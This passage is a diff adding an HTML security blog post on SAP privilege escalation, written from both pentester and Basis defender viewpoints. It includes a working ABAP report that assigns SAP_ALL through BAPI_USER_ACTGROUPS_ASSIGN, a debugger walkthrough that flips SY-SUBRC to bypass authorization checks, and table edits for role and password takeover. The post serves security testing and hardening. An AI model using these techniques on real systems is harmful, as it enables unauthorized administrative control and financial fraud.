@@ -1,0 +1,918 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>SAP Privilege Escalation: Breaking Roles & Profiles | MajidSec</title>
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:ital,wght@0,400;0,600;0,700;1,400&family=Syne:wght@400;700;800&family=Source+Serif+4:ital,wght@0,400;0,600;1,400&display=swap" rel="stylesheet"/>
+  <style>
+    :root {
+      --bg:      #0b0d12;
+      --bg2:     #10121a;
+      --bg3:     #161920;
+      --bg4:     #1c2030;
+      --border:  #1f2435;
+      --text:    #c9d1d9;
+      --muted:   #586069;
+      --muted2:  #8b949e;
+      --accent:  #79c0ff;
+      --green:   #56d364;
+      --red:     #ff7b72;
+      --yellow:  #e3b341;
+      --purple:  #d2a8ff;
+      --orange:  #ffa657;
+      --pink:    #f778ba;
+      --code-bg: #0d1117;
+    }
+    *, *::before, *::after { margin:0; padding:0; box-sizing:border-box; }
+    html { scroll-behavior:smooth; }
+    body {
+      background:var(--bg); color:var(--text);
+      font-family:'Source Serif 4',Georgia,serif;
+      font-size:1.1rem; line-height:1.85;
+    }
+
+    /* NAV */
+    nav {
+      position:sticky; top:0; z-index:200;
+      background:rgba(11,13,18,0.93); backdrop-filter:blur(16px);
+      border-bottom:1px solid var(--border);
+      display:flex; align-items:center; justify-content:space-between;
+      padding:0 2rem; height:52px;
+    }
+    .nav-brand {
+      font-family:'JetBrains Mono',monospace; font-size:0.85rem; font-weight:700;
+      color:var(--accent); text-decoration:none;
+    }
+    .nav-brand .prompt { color:var(--green); }
+    .nav-links { display:flex; gap:1.8rem; list-style:none; }
+    .nav-links a {
+      font-family:'JetBrains Mono',monospace; font-size:0.7rem;
+      letter-spacing:0.1em; text-transform:uppercase;
+      color:var(--muted2); text-decoration:none; transition:color .2s;
+    }
+    .nav-links a:hover { color:var(--text); }
+
+    /* HERO */
+    .hero {
+      position:relative; overflow:hidden;
+      padding:5.5rem 2rem 4.5rem;
+      border-bottom:1px solid var(--border);
+    }
+    .hero-bg {
+      position:absolute; inset:0; pointer-events:none;
+      background:
+        radial-gradient(ellipse 60% 55% at 20% 50%, rgba(121,192,255,0.05) 0%, transparent 65%),
+        radial-gradient(ellipse 50% 40% at 80% 20%, rgba(210,168,255,0.04) 0%, transparent 60%);
+    }
+    .hero-inner { position:relative; max-width:860px; margin:0 auto; }
+    .hero-eyebrow {
+      font-family:'JetBrains Mono',monospace; font-size:0.68rem;
+      letter-spacing:0.15em; text-transform:uppercase;
+      color:var(--purple); margin-bottom:1.2rem;
+      display:flex; align-items:center; gap:0.6rem;
+    }
+    .hero-eyebrow::before {
+      content:''; display:inline-block;
+      width:20px; height:1px; background:var(--purple);
+    }
+    .hero h1 {
+      font-family:'Syne',sans-serif;
+      font-size:clamp(2rem,5.5vw,3.6rem);
+      font-weight:800; line-height:1.1;
+      color:#e6edf3; letter-spacing:-0.03em; margin-bottom:1.3rem;
+    }
+    .hero h1 .hl { color:var(--purple); display:block; }
+    .hero-desc { font-size:1.05rem; color:var(--muted2); max-width:640px; margin-bottom:2rem; }
+    .hero-meta {
+      display:flex; align-items:center; gap:1.3rem; flex-wrap:wrap;
+      font-family:'JetBrains Mono',monospace; font-size:0.7rem;
+      color:var(--muted); letter-spacing:0.06em;
+    }
+    .hero-meta .sep { color:var(--border); }
+    .tag {
+      font-family:'JetBrains Mono',monospace; font-size:0.62rem;
+      letter-spacing:0.08em; text-transform:uppercase;
+      padding:.2em .65em; border-radius:3px; border:1px solid;
+    }
+    .t-purple { color:var(--purple); border-color:rgba(210,168,255,.3); background:rgba(210,168,255,.07); }
+    .t-red    { color:var(--red);    border-color:rgba(255,123,114,.3); background:rgba(255,123,114,.07); }
+    .t-yellow { color:var(--yellow); border-color:rgba(227,179,65,.3);  background:rgba(227,179,65,.07);  }
+    .t-blue   { color:var(--accent); border-color:rgba(121,192,255,.3); background:rgba(121,192,255,.07); }
+    .t-green  { color:var(--green);  border-color:rgba(86,211,100,.3);  background:rgba(86,211,100,.07);  }
+    .t-orange { color:var(--orange); border-color:rgba(255,166,87,.3);  background:rgba(255,166,87,.07);  }
+    .t-pink   { color:var(--pink);   border-color:rgba(247,120,186,.3); background:rgba(247,120,186,.07); }
+
+    /* LAYOUT */
+    .page { max-width:860px; margin:0 auto; padding:3.5rem 2rem 6rem; }
+
+    /* TOC */
+    .toc {
+      background:var(--bg2); border:1px solid var(--border);
+      border-left:3px solid var(--purple); border-radius:6px;
+      padding:1.4rem 1.6rem; margin-bottom:3rem;
+    }
+    .toc-label {
+      font-family:'JetBrains Mono',monospace; font-size:0.65rem;
+      letter-spacing:0.12em; text-transform:uppercase;
+      color:var(--purple); margin-bottom:0.8rem;
+    }
+    .toc ol { padding-left:1.3rem; }
+    .toc li {
+      font-family:'JetBrains Mono',monospace; font-size:0.78rem;
+      line-height:2.1; color:var(--muted2);
+    }
+    .toc a { color:var(--muted2); text-decoration:none; border:none; transition:color .2s; }
+    .toc a:hover { color:var(--purple); }
+
+    /* HEADINGS */
+    h2 {
+      font-family:'Syne',sans-serif; font-size:1.5rem; font-weight:700;
+      color:#e6edf3; letter-spacing:-0.02em;
+      margin:3.5rem 0 1rem;
+      padding-bottom:0.6rem; border-bottom:1px solid var(--border);
+      display:flex; align-items:center; gap:0.8rem;
+    }
+    h2 .sec-num {
+      font-family:'JetBrains Mono',monospace; font-size:0.68rem;
+      color:var(--purple); border:1px solid rgba(210,168,255,.3);
+      background:rgba(210,168,255,.07); padding:.15em .5em; border-radius:3px; font-weight:400;
+    }
+    h3 {
+      font-family:'Syne',sans-serif; font-size:1.1rem; font-weight:700;
+      color:var(--accent); margin:2.2rem 0 0.6rem;
+    }
+    h4 {
+      font-family:'JetBrains Mono',monospace; font-size:0.8rem; font-weight:600;
+      color:var(--yellow); margin:1.5rem 0 0.5rem;
+      text-transform:uppercase; letter-spacing:0.06em;
+    }
+    p { margin-bottom:1rem; }
+    a { color:var(--accent); text-decoration:none; border-bottom:1px solid rgba(121,192,255,.25); transition:border-color .2s; }
+    a:hover { border-color:var(--accent); }
+    strong { color:#e6edf3; font-weight:600; }
+    em { color:var(--purple); font-style:italic; }
+
+    /* CODE */
+    .code-block {
+      background:var(--code-bg); border:1px solid var(--border);
+      border-radius:6px; margin:1.6rem 0; overflow:hidden;
+    }
+    .code-header {
+      display:flex; align-items:center; justify-content:space-between;
+      padding:.45rem 1rem; background:var(--bg3);
+      border-bottom:1px solid var(--border);
+    }
+    .dots { display:flex; gap:5px; }
+    .dots span { width:10px; height:10px; border-radius:50%; }
+    .dots span:nth-child(1){background:#ff5f57}
+    .dots span:nth-child(2){background:#febc2e}
+    .dots span:nth-child(3){background:#28c840}
+    .code-lang {
+      font-family:'JetBrains Mono',monospace; font-size:0.62rem;
+      text-transform:uppercase; letter-spacing:.1em; color:var(--muted);
+    }
+    pre {
+      padding:1.1rem 1.3rem; overflow-x:auto;
+      font-family:'JetBrains Mono',monospace; font-size:0.8rem;
+      line-height:1.75; color:var(--text);
+    }
+    pre code { background:none; border:none; padding:0; font-size:inherit; color:inherit; }
+    code {
+      font-family:'JetBrains Mono',monospace; font-size:0.82em;
+      background:var(--bg4); color:var(--orange);
+      padding:.12em .4em; border-radius:3px; border:1px solid var(--border);
+    }
+    .kw  { color:var(--red); }
+    .fn  { color:var(--accent); }
+    .str { color:var(--green); }
+    .cmt { color:var(--muted); font-style:italic; }
+    .num { color:var(--yellow); }
+    .var { color:var(--orange); }
+    .hd  { color:var(--purple); }
+
+    /* CALLOUTS */
+    .callout {
+      border-radius:6px; padding:1rem 1.3rem; margin:1.6rem 0;
+      display:flex; gap:.9rem; align-items:flex-start;
+      border:1px solid; font-size:.97rem;
+    }
+    .callout-icon { font-size:1rem; flex-shrink:0; margin-top:.2rem; }
+    .callout.danger  { background:rgba(255,123,114,.06); border-color:rgba(255,123,114,.25); color:var(--red);    }
+    .callout.warning { background:rgba(227,179,65,.06);  border-color:rgba(227,179,65,.25);  color:var(--yellow); }
+    .callout.info    { background:rgba(121,192,255,.06); border-color:rgba(121,192,255,.25); color:var(--accent); }
+    .callout.tip     { background:rgba(86,211,100,.06);  border-color:rgba(86,211,100,.25);  color:var(--green);  }
+    .callout.purple  { background:rgba(210,168,255,.06); border-color:rgba(210,168,255,.25); color:var(--purple); }
+    .callout strong  { color:inherit; }
+
+    /* ATTACK STEPS */
+    .steps { margin:2rem 0; }
+    .step {
+      display:flex; gap:1.2rem; padding:1rem 0;
+      border-bottom:1px solid var(--border);
+    }
+    .step:last-child { border-bottom:none; }
+    .step-num {
+      font-family:'JetBrains Mono',monospace; font-size:0.65rem; font-weight:700;
+      width:28px; height:28px; flex-shrink:0; border-radius:50%;
+      border:1px solid rgba(210,168,255,.4); background:rgba(210,168,255,.08);
+      color:var(--purple); display:flex; align-items:center; justify-content:center;
+    }
+    .step-body { flex:1; }
+    .step-title {
+      font-family:'Syne',sans-serif; font-weight:700;
+      color:#e6edf3; font-size:.97rem; margin-bottom:.25rem;
+    }
+    .step-detail { font-size:.88rem; color:var(--muted2); line-height:1.6; }
+    .step-tags { margin-top:.4rem; display:flex; gap:.4rem; flex-wrap:wrap; }
+
+    /* MITRE */
+    .mitre {
+      font-family:'JetBrains Mono',monospace; font-size:0.62rem;
+      color:var(--purple); border:1px solid rgba(210,168,255,.25);
+      background:rgba(210,168,255,.06); padding:.15em .5em; border-radius:3px;
+      white-space:nowrap; display:inline-block; vertical-align:middle; margin-left:.4rem;
+    }
+
+    /* TABLE */
+    .table-wrap { overflow-x:auto; margin:1.5rem 0; }
+    table { width:100%; border-collapse:collapse; font-size:.83rem; }
+    th {
+      font-family:'JetBrains Mono',monospace; font-size:0.63rem;
+      text-transform:uppercase; letter-spacing:.08em;
+      color:var(--purple); background:var(--bg3);
+      padding:.6rem 1rem; border:1px solid var(--border); text-align:left;
+    }
+    td { padding:.6rem 1rem; border:1px solid var(--border); vertical-align:top; }
+    tr:nth-child(even) td { background:rgba(255,255,255,.015); }
+    .risk-c { color:var(--red);    font-weight:600; font-family:'JetBrains Mono',monospace; font-size:.73rem; }
+    .risk-h { color:var(--yellow); font-weight:600; font-family:'JetBrains Mono',monospace; font-size:.73rem; }
+    .risk-m { color:var(--green);  font-weight:600; font-family:'JetBrains Mono',monospace; font-size:.73rem; }
+
+    /* HIGHLIGHT BOX */
+    .highlight-box {
+      background:var(--bg2); border:1px solid var(--border);
+      border-radius:6px; padding:1.2rem 1.5rem; margin:1.5rem 0;
+    }
+    .highlight-box h4 { margin-top:0; }
+
+    /* PERSPECTIVE SWITCHER */
+    .dual-view {
+      display:grid; grid-template-columns:1fr 1fr; gap:1rem; margin:1.5rem 0;
+    }
+    @media(max-width:620px){ .dual-view { grid-template-columns:1fr; } }
+    .pov-card {
+      background:var(--bg2); border:1px solid var(--border);
+      border-radius:6px; padding:1.1rem 1.3rem;
+    }
+    .pov-label {
+      font-family:'JetBrains Mono',monospace; font-size:0.63rem;
+      text-transform:uppercase; letter-spacing:.1em; margin-bottom:.7rem;
+      display:flex; align-items:center; gap:.5rem;
+    }
+    .pov-label.red  { color:var(--red); }
+    .pov-label.blue { color:var(--accent); }
+    .pov-card ul { padding-left:1.2rem; font-size:.88rem; color:var(--muted2); line-height:1.9; }
+
+    hr { border:none; border-top:1px solid var(--border); margin:2.5rem 0; }
+
+    /* FOOTER */
+    footer {
+      border-top:1px solid var(--border); padding:2rem; text-align:center;
+      font-family:'JetBrains Mono',monospace; font-size:.68rem; color:var(--muted);
+    }
+    footer a { color:var(--muted); border:none; }
+    footer a:hover { color:var(--accent); }
+
+    /* ANIMS */
+    @keyframes fadeUp { from{opacity:0;transform:translateY(16px)} to{opacity:1;transform:translateY(0)} }
+    .hero-inner > * { animation:fadeUp .5s ease both; }
+    .hero-eyebrow{animation-delay:.05s} .hero h1{animation-delay:.12s}
+    .hero-desc{animation-delay:.18s}    .hero-meta{animation-delay:.24s}
+
+    @media(max-width:600px){
+      .page{padding:2rem 1rem 4rem} .hero{padding:3.5rem 1rem 3rem}
+      .hero h1{font-size:1.85rem} nav{padding:0 1rem}
+    }
+  </style>
+</head>
+<body>
+
+<nav>
+  <a class="nav-brand" href="#"><span class="prompt">$</span> MajidSec</a>
+  <ul class="nav-links">
+    <li><a href="#">Home</a></li>
+    <li><a href="#">Posts</a></li>
+    <li><a href="#">About</a></li>
+  </ul>
+</nav>
+
+<header class="hero">
+  <div class="hero-bg"></div>
+  <div class="hero-inner">
+    <div class="hero-eyebrow">SAP Authorization · Privilege Escalation</div>
+    <h1>
+      SAP Roles & Profiles:
+      <span class="hl">Breaking the Authorization Model</span>
+    </h1>
+    <p class="hero-desc">
+      How misconfigurations in SAP's role and profile model lead to privilege escalation — covering both the Penetration Tester's attack perspective and the Basis Security defense perspective.
+    </p>
+    <div class="hero-meta">
+      <span style="color:#e6edf3; font-weight:600; background:rgba(210,168,255,0.12); border:1px solid rgba(210,168,255,0.3); padding:0.2em 0.7em; border-radius:4px; font-size:0.78rem; letter-spacing:0.04em;">Majid Aljuhani</span>
+      <span class="sep">·</span>
+      <span style="font-family:'JetBrains Mono',monospace; font-size:0.7rem; color:var(--muted2);">Penetration Tester Expert &amp; Basis Security</span>
+      <span class="sep">·</span>
+      <span class="tag t-purple">Privilege Escalation</span>
+      <span class="tag t-red">SAP Security</span>
+      <span class="tag t-blue">Authorization</span>
+    </div>
+  </div>
+</header>
+
+<main class="page">
+
+  <div class="toc">
+    <div class="toc-label">// Contents</div>
+    <ol>
+      <li><a href="#model">SAP Authorization Model — How It's Supposed to Work</a></li>
+      <li><a href="#objects">Critical Authorization Objects — The Attack Surface</a></li>
+      <li><a href="#escalation">Privilege Escalation Paths — From Regular User to SAP_ALL</a></li>
+      <li><a href="#sod">SoD Violations — The Invisible Risk</a></li>
+      <li><a href="#technical">Technical Exploitation — Transactions & ABAP</a></li>
+      <li><a href="#suim">Enumeration with SUIM — The Attacker's Best Friend</a></li>
+      <li><a href="#basis-view">Basis Security View — What to Lock Down</a></li>
+      <li><a href="#detection">Detection — What to Monitor</a></li>
+    </ol>
+  </div>
+
+  <!-- ══════════════════════════════════════════ -->
+  <h2 id="model"><span class="sec-num">01</span> SAP Authorization Model — How It's Supposed to Work</h2>
+
+  <p>SAP's authorization model is layered. Understanding it is the prerequisite for breaking it. Every time a user runs a transaction or calls a function module, the ABAP kernel fires an <code>AUTHORITY-CHECK</code> statement that validates the user holds the required authorization object with the correct field values.</p>
+
+  <div class="highlight-box">
+    <h4>The Authorization Stack</h4>
+    <div class="table-wrap">
+      <table>
+        <thead><tr><th>Layer</th><th>What It Is</th><th>Example</th></tr></thead>
+        <tbody>
+          <tr><td><strong>Authorization Object</strong></td><td>Defines WHAT is protected and which fields control it</td><td><code>S_TCODE</code>, <code>S_DEVELOP</code>, <code>P_ORGIN</code></td></tr>
+          <tr><td><strong>Authorization</strong></td><td>An instance of an object with specific field values</td><td>S_TCODE with TCD = SE38</td></tr>
+          <tr><td><strong>Authorization Profile</strong></td><td>A collection of authorizations bundled together</td><td><code>SAP_ALL</code>, <code>T-BC830</code></td></tr>
+          <tr><td><strong>Role (Activity Group)</strong></td><td>Container for profiles + menu — assigned to users</td><td>Z_FI_ACCOUNTANT</td></tr>
+          <tr><td><strong>User</strong></td><td>Receives roles → inherits profiles → inherits authorizations</td><td>MAJID.AL, RFCUSER01</td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+
+  <p>The ABAP keyword that enforces this is:</p>
+
+  <div class="code-block">
+    <div class="code-header"><div class="dots"><span></span><span></span><span></span></div><span class="code-lang">abap</span></div>
+    <pre><span class="cmt">* Every sensitive transaction does this check internally</span>
+AUTHORITY-CHECK OBJECT <span class="str">'S_TCODE'</span>
+    ID <span class="str">'TCD'</span> FIELD <span class="str">'SE38'</span>.    <span class="cmt">"← Check if user can run SE38</span>
+
+IF sy-subrc &lt;&gt; <span class="num">0</span>.
+  MESSAGE <span class="str">'No authorization'</span> TYPE <span class="str">'E'</span>.  <span class="cmt">"← Block access</span>
+ENDIF.
+
+<span class="cmt">* The problem: some developers skip this check entirely</span>
+<span class="cmt">* Or use DUMMY authorization objects that always pass</span></pre>
+  </div>
+
+  <p>This is where the model breaks: <strong>developers can write ABAP programs that skip the check, use weak objects, or check the wrong fields</strong>. And Basis teams often grant overly broad roles to avoid support tickets. Both create privilege escalation paths.</p>
+
+  <!-- ══════════════════════════════════════════ -->
+  <h2 id="objects"><span class="sec-num">02</span> Critical Authorization Objects — The Attack Surface</h2>
+
+  <p>Out of hundreds of authorization objects, a few carry the highest risk. As a pentester, these are your targets. As a Basis Security team, these need tightest controls.</p>
+
+  <div class="table-wrap">
+    <table>
+      <thead>
+        <tr><th>Object</th><th>Controls</th><th>Dangerous Values</th><th>Risk</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><code>S_TCODE</code></td>
+          <td>Transaction code access</td>
+          <td>TCD = * (wildcard — all transactions)</td>
+          <td class="risk-c">CRITICAL</td>
+        </tr>
+        <tr>
+          <td><code>S_DEVELOP</code></td>
+          <td>ABAP development, debugging</td>
+          <td>ACTVT=01/02/03 + OBJTYPE=PROG/DEBUG</td>
+          <td class="risk-c">CRITICAL — RCE path</td>
+        </tr>
+        <tr>
+          <td><code>S_USER_GRP</code></td>
+          <td>User administration</td>
+          <td>ACTVT=01/02/08 + CLASS=* (all user groups)</td>
+          <td class="risk-c">CRITICAL — create admin users</td>
+        </tr>
+        <tr>
+          <td><code>S_RFC</code></td>
+          <td>RFC function module calls</td>
+          <td>RFC_NAME=* (all function modules)</td>
+          <td class="risk-c">CRITICAL — bypass all checks</td>
+        </tr>
+        <tr>
+          <td><code>S_ADMI_FCD</code></td>
+          <td>System administration functions</td>
+          <td>S_ADMI_FCD = NADM / UADM / PADM</td>
+          <td class="risk-c">CRITICAL</td>
+        </tr>
+        <tr>
+          <td><code>S_TABU_DIS</code></td>
+          <td>Table display (SE16/SE16N)</td>
+          <td>ACTVT=02/03 + DICBERCLS=* (edit any table)</td>
+          <td class="risk-h">HIGH — read/edit any DB table</td>
+        </tr>
+        <tr>
+          <td><code>S_DATASET</code></td>
+          <td>OS file system access from ABAP</td>
+          <td>PROGRAM=* + ACTVT=34 (read OS files)</td>
+          <td class="risk-h">HIGH — read /etc/passwd, SAP configs</td>
+        </tr>
+        <tr>
+          <td><code>P_ORGIN</code></td>
+          <td>HR data access</td>
+          <td>INFTY=* + SUBTY=* (all HR infotypes)</td>
+          <td class="risk-h">HIGH — all employee data</td>
+        </tr>
+        <tr>
+          <td><code>F_BKPF_BUK</code></td>
+          <td>FI document posting</td>
+          <td>ACTVT=01 + BUKRS=* (post in all companies)</td>
+          <td class="risk-h">HIGH — financial fraud</td>
+        </tr>
+        <tr>
+          <td><code>S_ALV_LAYO</code></td>
+          <td>ALV report layout</td>
+          <td>Seemingly harmless — often grants S_TABU_DIS bypass</td>
+          <td class="risk-m">MEDIUM — indirect escalation</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="callout purple">
+    <div><strong>Note:</strong> SAP allows <code>*</code> as a value in authorization fields, meaning "all values." A role granting <code>S_TCODE</code> with <code>TCD = *</code> gives access to every transaction in the system — including <code>SU01</code>, <code>SE38</code>, <code>SM59</code>, and <code>PFCG</code>. This is common in development systems and often sneaks into production via improperly maintained role copies.</div>
+  </div>
+
+  <!-- ══════════════════════════════════════════ -->
+  <h2 id="escalation"><span class="sec-num">03</span> Privilege Escalation Paths</h2>
+
+  <p>Here are the most reliable escalation chains a pentester will find in SAP environments. Each path starts from a low-privilege user and ends at full system control.</p>
+
+  <h3>Path A — SE38 / SA38 → ABAP Code Execution → SAP_ALL</h3>
+
+  <div class="dual-view">
+    <div class="pov-card">
+      <div class="pov-label red">🔴 Attacker View</div>
+      <ul>
+        <li>User has access to SE38 (ABAP Editor) or SA38 (Report Runner)</li>
+        <li>Write or run a report that calls <code>SUSR_USER_CHANGE_PASSWORD_RFC</code></li>
+        <li>Reset SAP* or DDIC password, log in with SAP_ALL</li>
+        <li>Alternatively: call <code>BAPI_USER_ACTGROUPS_ASSIGN</code> to grant SAP_ALL to own user</li>
+      </ul>
+    </div>
+    <div class="pov-card">
+      <div class="pov-label blue">🔵 Defender View</div>
+      <ul>
+        <li>SE38/SA38 access in production requires justification and approval</li>
+        <li>All programs in production should come via transport — SE38 edit should be locked (<code>rdisp/restrict_func</code>)</li>
+        <li>Monitor SE38 usage in SM20 (transaction start events)</li>
+        <li>Restrict <code>S_DEVELOP</code> with ACTVT 01/02 strictly</li>
+      </ul>
+    </div>
+  </div>
+
+  <div class="code-block">
+    <div class="code-header"><div class="dots"><span></span><span></span><span></span></div><span class="code-lang">abap — privilege escalation via BAPI (SE38)</span></div>
+    <pre><span class="cmt">* Run this in SE38 in production = instant privilege escalation</span>
+<span class="cmt">* Grants SAP_ALL profile to a user of your choice</span>
+REPORT z_privesc_demo.
+
+DATA: lt_activitygroups TYPE STANDARD TABLE OF bapiagrel,
+      ls_ag             TYPE bapiagrel,
+      lt_return         TYPE STANDARD TABLE OF bapiret2.
+
+ls_ag-agr_name = <span class="str">'SAP_ALL'</span>.    <span class="cmt">"← Or any role name</span>
+ls_ag-from_dat = sy-datum.
+ls_ag-to_dat   = <span class="str">'99991231'</span>.
+APPEND ls_ag TO lt_activitygroups.
+
+<span class="cmt">* Assign SAP_ALL to target user — no additional auth check here</span>
+CALL FUNCTION <span class="str">'BAPI_USER_ACTGROUPS_ASSIGN'</span>
+  EXPORTING
+    username         = <span class="str">'TARGET_USER'</span>   <span class="cmt">"← Or your own user</span>
+  TABLES
+    activitygroups   = lt_activitygroups
+    return           = lt_return.
+
+CALL FUNCTION <span class="str">'BAPI_TRANSACTION_COMMIT'</span>.
+WRITE: <span class="str">'Done — check SU01 for TARGET_USER'</span>.</pre>
+  </div>
+
+  <div class="callout danger">
+    <div><strong>Attack Note:</strong> This escalation works when <code>BAPI_USER_ACTGROUPS_ASSIGN</code> is callable without the caller holding <code>S_USER_GRP</code>. SAP's authorization check on this BAPI has historically been inconsistent across releases. Always test this in authorized assessments — it's one of the most common findings in SAP pentests.</div>
+  </div>
+
+  <h3>Path B — SU01 Access → Create Backdoor User</h3>
+
+  <div class="steps">
+    <div class="step">
+      <span class="step-num">1</span>
+      <div class="step-body">
+        <div class="step-title">User has partial SU01 access (common in helpdesk roles)</div>
+        <div class="step-detail">Helpdesk roles in SU01 should be scoped strictly for password resets and account unlocks. Granting <code>S_USER_GRP ACTVT=01</code> (Create User) as part of this role is beyond the required scope and opens a privilege escalation path.</div>
+        <div class="step-tags"><span class="tag t-yellow">Initial Access</span></div>
+      </div>
+    </div>
+    <div class="step">
+      <span class="step-num">2</span>
+      <div class="step-body">
+        <div class="step-title">Create a new dialog user in SU01</div>
+        <div class="step-detail">If ACTVT=01 is granted on S_USER_GRP with CLASS=* (or the target user group), the helpdesk user can create any new user — including one with an Administrator or Basis role.</div>
+      </div>
+    </div>
+    <div class="step">
+      <span class="step-num">3</span>
+      <div class="step-body">
+        <div class="step-title">Assign privileged role to new user via PFCG or SU01</div>
+        <div class="step-detail">If <code>S_USER_AGR</code> (role assignment authorization) is also granted without restriction, the new user can receive any role including SAP_ALL or Basis admin roles. Login with the new user = full compromise.</div>
+        <div class="step-tags"><span class="tag t-red">Privilege Escalation</span><span class="mitre">T1078</span></div>
+      </div>
+    </div>
+  </div>
+
+  <h3>Path C — S_TABU_DIS → Direct Table Edit → Password/Role Change</h3>
+
+  <p>Table maintenance (<code>S_TABU_DIS</code> with ACTVT=02) gives direct write access to SAP database tables. This bypasses all business logic and authorization checks in the application layer. <span class="mitre">T1565.001</span></p>
+
+  <div class="code-block">
+    <div class="code-header"><div class="dots"><span></span><span></span><span></span></div><span class="code-lang">abap — tables attackers target via SE16N / SM30</span></div>
+    <pre><span class="cmt">** HIGH-VALUE TABLES FOR PRIVILEGE ESCALATION **</span>
+
+<span class="cmt">-- USR02: User master — password hash, lock status, user type</span>
+<span class="cmt">   Modify BCODE / PASSCODE fields → password reset (legacy hash)</span>
+<span class="cmt">   Set UFLAG = 0 → unlock any user</span>
+
+<span class="cmt">-- AGR_USERS: Role assignments</span>
+<span class="cmt">   Insert row: MANDT=100, AGR_NAME='SAP_ALL', UNAME='TARGET'</span>
+<span class="cmt">   → Gives SAP_ALL to any user without going through SU01/PFCG</span>
+
+<span class="cmt">-- AGR_1251: Authorization values inside roles</span>
+<span class="cmt">   Modify field values to add wildcards to existing roles</span>
+<span class="cmt">   e.g., change S_RFC RFC_NAME from 'SYST' to '*'</span>
+
+<span class="cmt">-- RFCDES: RFC destinations (SM59)</span>
+<span class="cmt">   Read stored RFC passwords (some versions store in plaintext)</span>
+
+<span class="cmt">-- TVARVC: Custom variables used in authorization checks</span>
+<span class="cmt">   Modify org-level variables to expand scope of existing roles</span></pre>
+  </div>
+
+  <h3>Path D — Debug Mode in Production → Bypass Authorization Checks</h3>
+
+  <p>This is the most underestimated escalation path. Any user with <code>S_DEVELOP</code> and activity <code>DEBUG</code> can attach the ABAP debugger to a running session and modify variables at runtime — including the return code of <code>AUTHORITY-CHECK</code>. <span class="mitre">T1562</span></p>
+
+  <div class="code-block">
+    <div class="code-header"><div class="dots"><span></span><span></span><span></span></div><span class="code-lang">abap — debug bypass walkthrough</span></div>
+    <pre><span class="cmt">** HOW DEBUG BYPASS WORKS IN SAP **</span>
+
+<span class="cmt">1. User runs a transaction they don't have full access to (e.g., SU01)</span>
+<span class="cmt">2. Before the authorization check fires, user enables ABAP debugger</span>
+<span class="cmt">   → Type /H in transaction field and press Enter</span>
+
+<span class="cmt">3. Execution stops at AUTHORITY-CHECK statement:</span>
+AUTHORITY-CHECK OBJECT <span class="str">'S_USER_GRP'</span>
+    ID <span class="str">'CLASS'</span>  FIELD <span class="str">'SUPER'</span>
+    ID <span class="str">'ACTVT'</span>  FIELD <span class="str">'01'</span>.
+
+<span class="cmt">4. In debugger → go to variable SY-SUBRC</span>
+<span class="cmt">5. Change SY-SUBRC from 4 (no auth) to 0 (auth granted)</span>
+<span class="cmt">6. Press F8 (Continue) → authorization check passes!</span>
+
+<span class="cmt">** RESULT: User accesses any functionality despite lacking auth **
+** This works for: SU01, PFCG, SE38, SM30, and almost anything **</span></pre>
+  </div>
+
+  <div class="dual-view">
+    <div class="pov-card">
+      <div class="pov-label red">🔴 What the Pentester Finds</div>
+      <ul>
+        <li>Business users with S_DEVELOP / DEBUG in production</li>
+        <li>Often granted by Basis to "help" users troubleshoot</li>
+        <li>Debug bypass leaves no trace in standard audit logs</li>
+        <li>Can bypass payment approvals, create vendor bank accounts, reset passwords</li>
+      </ul>
+    </div>
+    <div class="pov-card">
+      <div class="pov-label blue">🔵 What Basis Should Do</div>
+      <ul>
+        <li>Remove S_DEVELOP entirely from non-developer users in PRD</li>
+        <li>Enable SM20 event DU9 (debug activation) alerting</li>
+        <li>Use Security Audit Log with minimum filter including debug events</li>
+        <li>Consider activating <code>rdisp/restrict_func = 1</code> to disable /H</li>
+      </ul>
+    </div>
+  </div>
+
+  <h3>Path E — Profile SAP_ALL via Emergency User (Firefighter)</h3>
+
+  <p>SAP GRC Access Control's Firefighter (Emergency Access Management) is designed for emergency situations — Firefighter IDs typically carry SAP_ALL or near-SAP_ALL access. Provisioning should be time-limited and log review must be enforced after each use. Without these controls, Firefighter access becomes a standing privilege escalation path rather than a controlled emergency measure.</p>
+
+  <div class="callout warning">
+    <div><strong>Firefighter Misconfiguration:</strong> Firefighter IDs shared between multiple users — no individual accountability. Firefighter log review not performed — no detection. Firefighter IDs active 24/7 instead of time-limited. Owner/Controller not properly separated. A pentester checks all of this in GRC transaction <code>/GRCPI/GRIA_EAM</code>.</div>
+  </div>
+
+  <!-- ══════════════════════════════════════════ -->
+  <h2 id="sod"><span class="sec-num">04</span> SoD Violations — The Invisible Risk</h2>
+
+  <p>Segregation of Duties (SoD) conflicts are not direct privilege escalation — they're business-logic fraud risks. But in a pentest context they represent <strong>the ability to execute a complete malicious business transaction end-to-end</strong> without needing another person's approval.</p>
+
+  <div class="table-wrap">
+    <table>
+      <thead>
+        <tr><th>SoD Conflict</th><th>Transaction 1</th><th>Transaction 2</th><th>Fraud Risk</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><strong>Vendor + Payment</strong></td>
+          <td>FK01 (Create Vendor)</td>
+          <td>F110 (Automatic Payment Run)</td>
+          <td class="risk-c">Create fake vendor → pay self</td>
+        </tr>
+        <tr>
+          <td><strong>Purchase Order + GR</strong></td>
+          <td>ME21N (Create PO)</td>
+          <td>MIGO (Goods Receipt)</td>
+          <td class="risk-h">Create PO and confirm delivery</td>
+        </tr>
+        <tr>
+          <td><strong>User Create + Role Assign</strong></td>
+          <td>SU01 (Create User)</td>
+          <td>PFCG (Assign Roles)</td>
+          <td class="risk-c">Create admin account for self</td>
+        </tr>
+        <tr>
+          <td><strong>Journal Entry + Approve</strong></td>
+          <td>FB50 (Post Document)</td>
+          <td>FBV0 (Approve Parked Document)</td>
+          <td class="risk-h">Post and approve own journal entries</td>
+        </tr>
+        <tr>
+          <td><strong>Salary + HR Infotype</strong></td>
+          <td>PA30 (Change HR master)</td>
+          <td>PC00_M99_CALC (Payroll run)</td>
+          <td class="risk-c">Modify salary → run payroll</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="code-block">
+    <div class="code-header"><div class="dots"><span></span><span></span><span></span></div><span class="code-lang">abap — SoD detection via SUIM (manual query)</span></div>
+    <pre><span class="cmt">** Finding Vendor Create + Payment SoD in SUIM **</span>
+
